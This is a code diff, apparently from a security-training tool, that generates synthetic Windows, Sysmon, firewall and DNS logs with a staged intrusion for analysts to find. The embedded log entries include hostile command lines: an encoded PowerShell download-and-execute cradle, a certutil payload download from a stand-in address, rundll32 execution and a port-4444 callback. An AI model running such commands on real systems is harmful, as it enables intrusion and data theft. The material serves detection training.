+  for(let i=0;i<110;i++){t=add(t,40+r()*110|0);const k=r()*ws.length|0,ip=ws[k],u=people[k],host=r()<.6?'FILESRV01':'DC01';
+    if(r()<.06){win(t,{EventID:4625,Computer:host,TargetUserName:u,IpAddress:ip,LogonType:3,Status:'0xC000006A'});t=add(t,9);}
+    win(t,{EventID:4624,Computer:host,TargetUserName:u,IpAddress:ip,LogonType:3,WorkstationName:'WS-'+ip.split('.')[3]});
+    win(add(t,60+r()*600|0),{EventID:4634,Computer:host,TargetUserName:u,LogonType:3});
+    dq(add(t,-2),doms[r()*doms.length|0],ip);
+    if(r()<.5)ufw(add(t,1),'gw01','ALLOW',ip,`192.0.2.${10+(r()*80|0)}`,'TCP',49152+(r()*16000|0),443,true);}
+  win(at(7,41,12),{EventID:4624,Computer:'FILESRV01',TargetUserName:'it_admin',IpAddress:'10.0.20.40',LogonType:3});
+  win(at(7,41,12),{EventID:4672,Computer:'FILESRV01',SubjectUserName:'it_admin'});
+  win(at(7,58,3),{EventID:4624,Computer:'JUMP01',TargetUserName:'vpn_ops',IpAddress:'10.8.0.12',LogonType:10});
+  t=at(7,35);for(let i=0;i<40;i++){t=add(t,120+r()*200|0);const ip=`${r()<.5?'203.0.113':'198.51.100'}.${[11,19,23,42,57,61,88,90,101,133,150,201][r()*12|0]}`;
+    ufw(t,'gw01','BLOCK',ip,'192.0.2.200','TCP',40000+(r()*20000|0),[23,445,3389,22,1433,5900][r()*6|0],false);}
+  t=at(7,32);for(let i=0;i<45;i++){t=add(t,150+r()*200|0);dq(t,doms[r()*doms.length|0],'10.0.20.15');}
+  t=at(7,40);[['explorer.exe','chrome.exe','"C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe"'],['explorer.exe','OUTLOOK.EXE','"C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE"'],['explorer.exe','EXCEL.EXE','"C:\\Program Files\\Microsoft Office\\root\\Office16\\EXCEL.EXE" Budget_2027.xlsx'],['services.exe','svchost.exe','C:\\Windows\\system32\\svchost.exe -k netsvcs']].forEach(([pp,im,cl],i)=>{
+    const dir=/svchost|services/.test(im)?'C:\\Windows\\System32\\':/chrome/.test(im)?'C:\\Program Files\\Google\\Chrome\\Application\\':'C:\\Program Files\\Microsoft Office\\root\\Office16\\';
+    sm(add(t,i*400),{EventID:1,Computer:'WS-FIN-07',User:'TEI\\mwilson',ParentImage:(/explorer/.test(pp)?'C:\\Windows\\':'C:\\Windows\\System32\\')+pp,Image:dir+im,CommandLine:cl});});
+  for(let i=0;i<12;i++)sm(at(7,45+i*4,r()*50|0),{EventID:3,Computer:'WS-FIN-07',User:'TEI\\mwilson',Image:'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe',SourceIp:'10.0.20.15',DestinationIp:`192.0.2.${20+(r()*60|0)}`,DestinationPort:443});
+  sm(at(7,50,30),{EventID:3,Computer:'WS-FIN-07',User:'TEI\\svc_inventory',Image:'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',SourceIp:'10.0.20.15',DestinationIp:'10.0.0.10',DestinationPort:5985});
+  sm(at(8,2,0),{EventID:10,Computer:'WS-FIN-07',SourceImage:'C:\\ProgramData\\Microsoft\\Windows Defender\\Platform\\4.18.24090.11-0\\MsMpEng.exe',TargetImage:'C:\\Windows\\system32\\lsass.exe',GrantedAccess:'0x1010'});
+  // ---- attack thread 1: Remote Desktop from the internet to JUMP01
+  win(at(7,52,40),{EventID:4624,Computer:'JUMP01',TargetUserName:'contractor1',IpAddress:'203.0.113.80',LogonType:10,WorkstationName:'KALI'});
+  // ---- attack thread 2: malicious document on WS-FIN-07, then FILESRV01
+  const PS='C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',WORD='C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE';
+  sm(at(8,10,0),{EventID:1,Computer:'WS-FIN-07',User:'TEI\\mwilson',ParentImage:'C:\\Program Files\\Microsoft Office\\root\\Office16\\OUTLOOK.EXE',Image:WORD,CommandLine:'"WINWORD.EXE" /n "C:\\Users\\mwilson\\AppData\\Local\\Microsoft\\Windows\\INetCache\\Content.Outlook\\Q4_Invoice.docm"'});
+  sm(at(8,10,40),{EventID:1,Computer:'WS-FIN-07',User:'TEI\\mwilson',ParentImage:WORD,Image:PS,CommandLine:'powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AdQBwAGQAYQB0AGUALQBjAGQAbgAtAGMAaABlAGMAawAuAGUAeABhAG0AcABsAGUALwBzACcAKQA='});
+  const al='abcdefghijklmnopqrstuvwxyz0123456789';
+  for(let i=0;i<11;i++){const d=Array.from({length:14},()=>al[r()*36|0]).join('')+'.example';const tt=at(8,10,42+i);dq(tt,d,'10.0.20.15');dr(add(tt,0),d,'NXDOMAIN');}
+  dq(at(8,10,55),'update-cdn-check.example','10.0.20.15');dr(at(8,10,55),'update-cdn-check.example','198.51.100.77');
+  sm(at(8,10,57),{EventID:3,Computer:'WS-FIN-07',User:'TEI\\mwilson',Image:PS,SourceIp:'10.0.20.15',DestinationIp:'198.51.100.77',DestinationPort:443});
+  ufw(at(8,10,57),'gw01','ALLOW','10.0.20.15','198.51.100.77','TCP',51544,443,true);
+  sm(at(8,12,30),{EventID:1,Computer:'WS-FIN-07',User:'TEI\\mwilson',ParentImage:PS,Image:'C:\\Windows\\System32\\certutil.exe',CommandLine:'certutil.exe -urlcache -split -f http://198.51.100.77/a.dll C:\\Users\\Public\\a.dll'});
+  sm(at(8,13,10),{EventID:1,Computer:'WS-FIN-07',User:'TEI\\mwilson',ParentImage:PS,Image:'C:\\Windows\\System32\\rundll32.exe',CommandLine:'rundll32.exe C:\\Users\\Public\\a.dll,Start'});
+  sm(at(8,13,15),{EventID:3,Computer:'WS-FIN-07',User:'TEI\\mwilson',Image:'C:\\Windows\\System32\\rundll32.exe',SourceIp:'10.0.20.15',DestinationIp:'198.51.100.77',DestinationPort:4444});
+  ufw(at(8,13,15),'gw01','ALLOW','10.0.20.15','198.51.100.77','TCP',51602,4444,true);
+  t=at(8,15,0);for(let i=0;i<55;i++){t=add(t,58+r()*4|0);const hex=Array.from({length:48},()=>'0123456789abcdef'[r()*16|0]).join('');dq(t,`${hex}.cdn-sync.example`,'10.0.20.15');}
+  sm(at(8,20,5),{EventID:10,Computer:'WS-FIN-07',SourceImage:'C:\\Windows\\System32\\rundll32.exe',TargetImage:'C:\\Windows\\system32\\lsass.exe',GrantedAccess:'0x1010'});
+  [21,22,23,25,53,80,110,135,139,143,389,443,445,1433,3306,3389,5432,5900,5985,8080,8443].forEach((p,i)=>ufw(at(8,40,i),'filesrv01',[135,139,445].includes(p)?'ALLOW':'BLOCK','10.0.20.15','10.0.20.5','TCP',52000+i,p,false));
+  ['administrator','administrator','admin','administrator','it_admin','admin','administrator','it_admin','admin','administrator','it_admin','administrator'].forEach((u,i)=>win(at(8,45,i*3),{EventID:4625,Computer:'FILESRV01',TargetUserName:u,IpAddress:'10.0.20.15',LogonType:3,Status:'0xC000006A',WorkstationName:'WS-FIN-07'}));
+  win(at(8,45,45),{EventID:4624,Computer:'FILESRV01',TargetUserName:'it_admin',IpAddress:'10.0.20.15',LogonType:3,WorkstationName:'WS-FIN-07'});
+  win(at(8,45,45),{EventID:4672,Computer:'FILESRV01',SubjectUserName:'it_admin'});
+  win(at(8,50,10),{EventID:4720,Computer:'FILESRV01',TargetUserName:'helpdesk_svc',SubjectUserName:'it_admin'});
+  win(at(8,50,20),{EventID:4732,Computer:'FILESRV01',TargetUserName:'Administrators',MemberName:'helpdesk_svc',SubjectUserName:'it_admin'});
+  win(at(8,52,0),{EventID:7045,Channel:'System',Computer:'FILESRV01',ServiceName:'WinUpdateSvc',ImagePath:'C:\\Users\\Public\\a.exe',StartType:'auto start'});
+  win(at(8,55,0),{EventID:1102,Computer:'FILESRV01',SubjectUserName:'it_admin'});
+  const sortL=a=>a.sort((x,y)=>x.d-y.d).map(x=>x.l).join('\n');
+  const sortJ=a=>a.map(l=>[JSON.parse(l).TimeCreated,l]).sort((x,y)=>x[0]<y[0]?-1:x[0]>y[0]?1:0).map(x=>x[1]).join('\n');
+  return INC.c={winsec:sortJ(W),sysmon:sortJ(SY),firewall:sortL(FWL),dns:sortL(D)};}
 const SAMPLES={
+ winsec(){return INC().winsec;},
+ sysmon(){return INC().sysmon;},
+ firewall(){return INC().firewall;},
+ dns(){return INC().dns;},
  auth(){const r=rng(7),L=[];let t=new Date(YEAR,10,20,8,0,0);const step=s=>t=new Date(+t+s*1000);const users=['alice','bob','dev_kim','ops'];let pid=2100;
   const line=(m,prog='sshd')=>L.push(`${sys(t)} web01 ${prog}[${pid++}]: ${m}`);
   for(let i=0;i<40;i++){step(300+r()*900|0);const u=users[r()*4|0],ip=`10.0.0.${10+(r()*20|0)}`;if(r()<.15)line(`Failed password for ${u} from ${ip} port ${40000+(r()*9999|0)} ssh2`);step(15);line(`Accepted publickey for ${u} from ${ip} port ${40000+(r()*9999|0)} ssh2`);}
@@ -957,6 +1227,8 @@ const SAMPLES={
   // after a password rotation, the backup account keeps trying its old password
   step(1500);for(let i=0;i<6;i++){step(12+(r()*4|0));sl(`Failed password for svc_backup from 10.0.0.60 port ${43000+i} ssh2`);}
   step(5);sl(`pam_unix(sshd:auth): password for user svc_backup has expired (password aged)`);
+  // the backup software checks for updates every five minutes (looks like beaconing, but it is normal)
+  for(let i=0;i<12;i++){step(300);sl(`query[A] updates.backup-vendor.example from 10.0.0.60`,'dnsmasq');}
   return L.join('\n');},
  agent(){const L=[];let t=Date.UTC(YEAR,10,20,16,0,0);const e=o=>{t+=7000;L.push(JSON.stringify(Object.assign({timestamp:new Date(t).toISOString(),host:'ai-agent-01'},o)));};
   const notes=['Quarterly summary: revenue steady, no incidents.','Meeting notes: ship v2 on Friday.','Customer asked about refund policy.'];
